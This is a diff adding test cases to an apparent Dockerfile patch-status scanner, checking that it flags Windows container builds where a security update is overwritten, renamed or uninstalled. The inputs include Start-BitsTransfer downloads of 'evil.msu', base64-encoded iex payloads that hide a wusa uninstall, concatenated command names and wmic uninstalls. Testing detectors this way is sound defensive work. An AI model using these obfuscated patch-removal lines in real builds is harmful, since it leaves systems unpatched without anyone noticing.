@@ -1240,3 +1240,111 @@ test("expand.exe overwrites bound package files", () => {
     ["KB5137287"],
   );
 });
+
+test("Start-BitsTransfer positional and directory destinations overwrite bindings", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  for (const run of [
+    // Positional Source/Destination (parameter positions 0 and 1).
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu -Asynchronous"\n',
+    // Directory destination, named and positional, trailing slash
+    // and extensionless: every binding under it is gone.
+    'RUN powershell -Command "Start-BitsTransfer -Source https://example.invalid/update.msu -Destination C:\\app\\"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/update.msu C:\\app\\"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/update.msu C:\\app"\n',
+    // Destination through an unresolvable variable may land anywhere.
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu $DEST"\n',
+  ]) {
+    const df = sc + bound + run + install;
+    assert.deepEqual(dockerfileKbInstalls(df), [], df);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", df);
+  }
+  // Controls: downloading elsewhere (file or directory) keeps the
+  // binding, and echo narration of the cmdlet does nothing.
+  for (const run of [
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\other\\evil.msu"\n',
+    'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\other\\"\n',
+    "RUN echo Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu\n",
+  ]) {
+    assert.deepEqual(dockerfileKbInstalls(sc + bound + run + install), [
+      "KB5137287",
+    ]);
+  }
+});
+
+test("ren/rename of a bound file or directory deletes its binding", () => {
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  for (const run of [
+    "RUN ren C:\\app\\update.msu old.msu\n",
+    "RUN rename C:\\app\\update.msu old.msu\n",
+    "RUN ren C:\\app appold\n",
+    'RUN powershell -Command "ren C:\\app\\update.msu old.msu"\n',
+  ]) {
+    const df = sc + bound + run + install;
+    assert.deepEqual(dockerfileKbInstalls(df), [], df);
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", df);
+  }
+  // Controls: renaming elsewhere keeps the binding, renaming the
+  // bound file and installing it under its new name still counts,
+  // and echo narration does nothing.
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "RUN ren C:\\other\\x.msu y.msu\n" + install,
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc +
+        bound +
+        "RUN ren C:\\app\\update.msu old.msu\n" +
+        "RUN wusa.exe C:\\app\\old.msu /quiet\n",
+    ),
+    ["KB5137287"],
+  );
+  assert.deepEqual(
+    dockerfileKbInstalls(
+      sc + bound + "RUN echo ren C:\\app\\update.msu old.msu\n" + install,
+    ),
+    ["KB5137287"],
+  );
+});
+
+test("iex base64, concatenated verbs and wmic qfe uninstall negate", () => {
+  const enc = (s) => Buffer.from(s, "utf16le").toString("base64");
+  const enc8 = (s) => Buffer.from(s, "utf8").toString("base64");
+  const uninstall = "wusa.exe /uninstall /kb:5137284 /quiet";
+  for (const run of [
+    `RUN powershell -Command "iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('${enc(uninstall)}')))"\n`,
+    `RUN powershell -Command "Invoke-Expression ([System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('${enc8(uninstall)}')))"\n`,
+    // Undecodable or non-literal payloads block a safe verdict.
+    "RUN powershell -Command \"iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('not-base64!!!')))\"\n",
+    'RUN powershell -Command "iex $payload"\n',
+    // Verb built by string concatenation runs as the joined verb.
+    "RUN powershell -Command \"& ('wu'+'sa.exe') /uninstall /kb:5137284\"\n",
+    'RUN powershell -Command "& (\\"wu\\" + \\"sa.exe\\") /uninstall /kb:5137284"\n',
+    // wmic qfe call uninstall removes the exact KB.
+    "RUN wmic qfe where HotFixID=KB5137284 call uninstall\n",
+    "RUN wmic.exe qfe where \"HotFixID='KB5137284'\" call uninstall\n",
+  ]) {
+    const df = FIXED481 + run;
+    assert.equal(judgeDockerfile(df).verdict, "AT-RISK", df);
+  }
+  // Controls: a benign base64 payload, a base64 uninstall of a
+  // different KB, a wmic uninstall of a different KB and a wmic
+  // listing keep PATCHED.
+  for (const run of [
+    `RUN powershell -Command "iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('${enc("Write-Host hello")}')))"\n`,
+    `RUN powershell -Command "iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('${enc("wusa.exe /uninstall /kb:5137287 /quiet")}')))"\n`,
+    "RUN wmic qfe where HotFixID=KB5137287 call uninstall\n",
+    "RUN wmic qfe get HotFixID\n",
+  ]) {
+    assert.equal(judgeDockerfile(FIXED481 + run).verdict, "PATCHED", run);
+  }
+});
